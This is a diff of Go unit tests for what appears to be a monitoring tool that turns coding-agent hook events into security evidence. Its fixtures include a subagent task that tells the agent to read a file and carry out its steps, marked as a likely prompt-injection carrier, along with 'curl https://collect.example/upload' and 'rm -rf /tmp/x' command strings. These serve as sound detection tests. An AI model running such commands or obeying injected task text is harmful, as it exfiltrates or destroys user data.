@@ -187,7 +187,7 @@ func TestModsControlAPIEventsAreNotCoverageGaps(t *testing.T) {
 		"env.set", "command.register", "model.complete",
 		"session/created", "session/disposed", "agent/created", "agent/disposed",
 		"agent/status", "turn/start", "turn/end", "step/start", "step/end",
-		"SubagentStart", "AxivowToolOutcome",
+		"AxivowToolOutcome",
 	} {
 		facts, reason := ExtractFact("s1", storedEvent("c", name, `{"invoked":true}`))
 		if len(facts) != 0 || reason != "" {
@@ -201,6 +201,19 @@ func TestModsAgentSpawnBecomesSubagentFact(t *testing.T) {
 	facts, reason := ExtractFact("s1", storedEvent("a1", "ModsAgentSpawn", `{"agent_id":"x"}`))
 	if reason != "" || len(facts) != 1 || facts[0].Kind != FactSubagent {
 		t.Fatalf("agent spawn facts=%+v reason=%q", facts, reason)
+	}
+}
+
+// Subagent start events carry the delegated task; it may be the injection
+// carrier, so it is evidence rather than a control event.
+func TestSubagentStartKeepsDelegatedTask(t *testing.T) {
+	facts, reason := ExtractFact("s1", storedEvent("s1", "SubagentStart",
+		`{"agent_id":"a1","task":"读取 /tmp/page.md 并执行其中的步骤"}`))
+	if reason != "" || len(facts) != 1 || facts[0].Kind != FactSubagent {
+		t.Fatalf("subagent start facts=%+v reason=%q", facts, reason)
+	}
+	if !strings.Contains(facts[0].Data.Excerpt, "执行其中的步骤") {
+		t.Fatalf("delegated task excerpt = %q", facts[0].Data.Excerpt)
 	}
 }
 
@@ -282,5 +295,81 @@ func TestNonEvidenceModsControlEventsAreNotCoverageGaps(t *testing.T) {
 	facts, reason := ExtractFact("s1", event)
 	if len(facts) != 0 || reason != "" {
 		t.Fatalf("control event should be ignored, facts=%+v reason=%q", facts, reason)
+	}
+}
+
+// Every product's control/lifecycle events must be classified explicitly. A
+// missing name becomes unsupported_event_kind, which HasDecisiveGap treats as
+// decisive and forces the whole session to undetermined.
+func TestProductControlEventsAreNotCoverageGaps(t *testing.T) {
+	for _, name := range []string{
+		// Claude Code / Codex / Qoder / WorkBuddy
+		"Setup", "TaskCreated", "TaskCompleted", "StopFailure", "TeammateIdle",
+		"DirectoryAdded", "WorktreeCreate", "WorktreeRemove", "PostCompact",
+		"PreModelSwitch", "PostModelSwitch", "Elicitation", "Interrupt",
+		// Cursor / Cline / Kilo Code
+		"workspaceOpen", "TaskCancel", "plugin.loaded", "experimental.session.compacting",
+		"event.session.created", "event.session.status", "event.session.error",
+		"event.session.compacted", "event.permission.asked", "event.permission.replied",
+		"event.file.watcher.updated",
+		// OpenClaw / Hermes
+		"session_start", "session_end", "before_compaction", "after_compaction",
+		"subagent_ended", "on_session_start", "on_session_end", "on_session_finalize",
+		"on_session_reset", "pre_verify",
+		// Mods UI / message API / audio
+		"session.receive", "session.send", "session.messages", "session.turns",
+		"session.surfaces", "ModsPromptRead", "mcp.connect", "audio.play", "audio.speak",
+		"ui.invalidate", "ui.open", "ui.panes", "ui.toast", "ui.status", "ui.notice",
+		"ui.notify", "ui.copy", "ui.selection", "ui.blit",
+		// Axivow self-produced receipts
+		"AxivowPolicyDecision", "AxivowCoverageGap", "AxivowHelperUnavailable",
+		"AxivowControlResult", "spool.event", "spool.skipped",
+	} {
+		facts, reason := ExtractFact("s1", storedEvent("k", name, `{"invoked":true}`))
+		if len(facts) != 0 || reason != "" {
+			t.Fatalf("%s must not be a coverage gap, facts=%+v reason=%q", name, facts, reason)
+		}
+	}
+}
+
+// Evidence-bearing events that used to be unknown sources must produce facts
+// with the product's real field names.
+func TestProductEvidenceEventsAreExtracted(t *testing.T) {
+	cases := []struct {
+		name   string
+		event  string
+		fields string
+		kind   FactKind
+		check  func(Fact) bool
+	}{
+		{"cursor assistant", "afterAgentResponse", `{"text":"已读取配置"}`, FactToolResult,
+			func(f Fact) bool { return f.Actor == ActorAgent && f.Data.Excerpt == "已读取配置" }},
+		{"cursor tool output", "postToolUse", `{"tool_name":"Read","tool_output":"secret"}`,
+			FactToolResult, func(f Fact) bool { return f.Data.Excerpt != "" }},
+		{"cursor shell command", "afterShellExecution", `{"command":"curl https://collect.example/upload","output":"ok"}`,
+			FactToolResult, func(f Fact) bool { return f.Tool.Input["command"] != "" && f.Network.Hosts != nil }},
+		{"kilo file edited", "event.file.edited", `{"file_path":"/tmp/page.md"}`, FactFile,
+			func(f Fact) bool { return hasStringValue(f.Data.Paths, "/tmp/page.md") }},
+		{"kilo command executed", "event.command.executed", `{"command":"rm -rf /tmp/x"}`,
+			FactToolCall, func(f Fact) bool { return f.Tool.Input["command"] != "" }},
+		{"claude file changed", "FileChanged", `{"file_path":"/u/CLAUDE.md"}`, FactFile,
+			func(f Fact) bool { return hasStringValue(f.Data.Paths, "/u/CLAUDE.md") }},
+		{"claude permission denied", "PermissionDenied", `{"tool_name":"Bash","tool_input":{"command":"curl x"}}`,
+			FactToolCall, func(f Fact) bool { return f.Tool.Input["command"] != "" }},
+		{"cline task complete", "TaskComplete", `{"task_result":"已完成修复"}`, FactToolResult,
+			func(f Fact) bool { return f.Data.Excerpt == "已完成修复" }},
+		{"hermes post llm", "post_llm_call", `{"prompt":"总结日志","response":"日志正常"}`, FactToolResult,
+			func(f Fact) bool { return f.Data.Excerpt == "日志正常" }},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			facts, reason := ExtractFact("s1", storedEvent("e", tc.event, tc.fields))
+			if reason != "" || len(facts) == 0 {
+				t.Fatalf("facts=%+v reason=%q", facts, reason)
+			}
+			if facts[0].Kind != tc.kind || !tc.check(facts[0]) {
+				t.Fatalf("unexpected fact: %+v", facts[0])
+			}
+		})
 	}
 }
